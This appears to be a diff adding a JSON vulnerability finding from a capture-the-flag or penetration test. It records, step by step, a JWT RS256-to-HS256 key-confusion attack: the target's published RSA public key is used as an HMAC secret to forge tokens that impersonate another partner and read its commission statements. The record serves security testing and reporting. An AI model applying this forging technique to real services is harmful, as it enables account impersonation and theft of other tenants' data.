@@ -1,0 +1,18 @@
+{
+  "target": "https://2a95f3cbd6be804ca757.ctfbox.net/",
+  "finding": "JWT RS256->HS256 key confusion on Partner API v1 (cross-tenant partner impersonation)",
+  "date": "2026-12-20",
+  "steps": [
+    {"step": "Signup->login->apply partner (legit)", "result": "partner id PA-S3GDUQM4, RS256 JWT kid=fm-partner-f, claims {exp,iat,scope:partner,sub:PA-S3GDUQM4}"},
+    {"step": "Public key disclosure", "endpoint": "GET /api/partner/v1/keys", "result": "200, RSA public key kid fm-partner-f (n,e,pem) unauthenticated"},
+    {"step": "Partner id leak via public itinerary", "endpoint": "GET /api/v1/itineraries/itin_e6e1ecfafbb5c658", "result": "200, partner PA-3RYPFXUC = Nettlewharf Travel"},
+    {"step": "Forge HS256 token", "header": {"alg":"HS256","kid":"fm-partner-f","typ":"JWT"}, "payload": {"scope":"partner","sub":"PA-3RYPFXUC"}, "secret": "published RSA public PEM (stripped)"},
+    {"step": "v1 session accepted forged token", "endpoint": "GET /api/partner/v1/session", "status": 200, "body": {"partner":"PA-3RYPFXUC","name":"Nettlewharf Travel","scope":"partner"}},
+    {"step": "Cross-tenant commissions disclosure", "endpoint": "GET /api/partner/v1/commissions?partner=PA-3RYPFXUC", "status": 200, "body": {"partner":"PA-3RYPFXUC","statements":[{"month":"2025-09","total_pence":120000},{"month":"2025-10","total_pence":122500},{"month":"2025-11","total_pence":125000},{"month":"2025-12","total_pence":127500},{"month":"2026-01","total_pence":130000}]}},
+    {"step": "v2 does NOT accept HS256 (confirms v1-only confusion)", "endpoint": "GET /api/partner/v2/profile with forged token", "status": 401, "body": {"error":"invalid_token"}},
+    {"step": "Control: token for unknown partner rejected", "endpoint": "GET /api/partner/v1/session with sub PA-00000000", "status": 401, "body": {"error":"invalid_token"}}
+  ],
+  "severity": "high",
+  "cwe": ["CWE-347", "CWE-639"],
+  "impact": "Any attacker with a free account can obtain a partner token, forge tokens (using the published public key as HMAC secret) for any partner ID, and read that partner's commission statements/identity on v1 endpoints."
+}
